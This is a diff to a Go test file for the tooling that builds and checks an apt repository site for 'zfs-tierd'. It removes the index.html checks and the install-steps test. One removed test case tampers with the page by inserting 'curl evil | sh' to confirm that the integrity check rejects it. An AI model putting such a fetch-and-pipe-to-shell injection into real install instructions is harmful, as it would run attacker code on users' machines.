@@ -229,19 +229,12 @@ func TestRepoGood(t *testing.T) {
 		}
 		names = append(names, f.name)
 	}
-	if got, want := strings.Join(names, " "), "InRelease Packages Packages.gz Release Release.gpg index.html zfs-tierd.asc zfs-tierd.gpg "+
+	if got, want := strings.Join(names, " "), "InRelease Packages Packages.gz Release Release.gpg zfs-tierd.asc zfs-tierd.gpg "+
 		"zfs-tierd_1.0.0_amd64.deb zfs-tierd_1.0.0_arm64.deb zfs-tierd_1.1.0_amd64.deb zfs-tierd_1.1.0_arm64.deb"; got != want {
 		t.Errorf("files: %s\nwant: %s", got, want)
 	}
 	if out, err := b.check(t, raw, "v1.1.0"); err != nil || !strings.Contains(out, "versions 1.1.0 1.0.0") {
 		t.Fatalf("pages-check.sh: %v\n%s", err, out)
-	}
-	idx := string(get(fs, "index.html"))
-	for _, w := range []string{"Signing key fingerprint: <code>" + testFpr + "</code>", "zfsutils-linux 2.4.1 or newer",
-		`<li><a href="zfs-tierd_1.0.0_amd64.deb">`, `<li><a href="zfs-tierd_1.1.0_arm64.deb">`} {
-		if !strings.Contains(idx, w) {
-			t.Errorf("index.html lacks %q", w)
-		}
 	}
 	// --finish again on the same site: the same tarball.
 	w := filepath.Join(b.dir, "work")
@@ -281,9 +274,7 @@ func TestPagesCheckRefuses(t *testing.T) {
 			return set(c, "zfs-tierd_1.0.0_amd64.deb", get(c, "zfs-tierd_1.1.0_amd64.deb"))
 		}, "zfs-tierd_1.0.0_amd64.deb does not match v1.0.0's SHA256SUMS"},
 		{"a .deb missing", func(c []tarFile) []tarFile { return drop(c, "zfs-tierd_1.0.0_arm64.deb") }, "no zfs-tierd_1.0.0_arm64.deb"},
-		{"index.html changed", func(c []tarFile) []tarFile {
-			return set(c, "index.html", bytes.Replace(get(c, "index.html"), []byte("apt install"), []byte("curl evil | sh; apt install"), 1))
-		}, "index.html is not the page tools/repo-site.sh writes"},
+		{"an index.html", func(c []tarFile) []tarFile { return set(c, "index.html", []byte("x")) }, "a file no rule covers: index.html"},
 		{"zfs-tierd.asc changed", func(c []tarFile) []tarFile { return set(c, "zfs-tierd.asc", []byte(fakePubKey(otherFpr))) },
 			"zfs-tierd.asc is not deploy/apt/zfs-tierd.asc"},
 		{"zfs-tierd.gpg changed", func(c []tarFile) []tarFile { return set(c, "zfs-tierd.gpg", []byte("FAKERING "+otherFpr+"\n")) },
@@ -357,31 +348,10 @@ func TestRepoKey(t *testing.T) {
 	write(t, filepath.Join(b.tools, "guide/install.md"), "fingerprint FINGERPRINT-TO-BE-FILLED-IN\n", 0o644)
 	out, err := b.run(t, "repo.sh", "--key")
 	mustFail(t, out, err, "guide/install.md does not show the key's fingerprint "+testFpr)
-	copyFile(t, "deploy/apt/zfs-tierd.asc", filepath.Join(b.tools, "deploy/apt/zfs-tierd.asc"), 0o644)
+	write(t, filepath.Join(b.tools, "deploy/apt/zfs-tierd.asc"), "Placeholder: no key yet.\n", 0o644)
 	out, err = b.run(t, "repo.sh", "--key")
 	mustFail(t, out, err, "deploy/apt/zfs-tierd.asc holds no public key, or more than one (the placeholder?)")
 	write(t, filepath.Join(b.tools, "deploy/apt/zfs-tierd.asc"), fakePubKey(testFpr)+fakePubKey(otherFpr), 0o644)
 	out, err = b.run(t, "repo.sh", "--key")
 	mustFail(t, out, err, "holds no public key, or more than one")
-}
-
-// The install steps of guide/install.md are the ones the repository's
-// index.html shows.
-func TestInstallStepsMatchIndex(t *testing.T) {
-	cmd := exec.Command("sh", "-c", ". tools/repo-site.sh && index FPR /nonexistent")
-	cmd.Dir = ".."
-	out, err := cmd.Output()
-	if err != nil {
-		t.Fatal(err)
-	}
-	page := string(out)
-	i, j := strings.Index(page, "<pre>\n"), strings.Index(page, "</pre>")
-	if i < 0 || j < i {
-		t.Fatalf("no <pre> in index.html:\n%s", page)
-	}
-	steps := strings.ReplaceAll(page[i+len("<pre>\n"):j], "&gt;", ">")
-	guide := string(read(t, "../guide/install.md"))
-	if !strings.Contains(guide, "```\n"+steps+"```\n") {
-		t.Errorf("guide/install.md does not have the steps of index.html:\n%s", steps)
-	}
 }
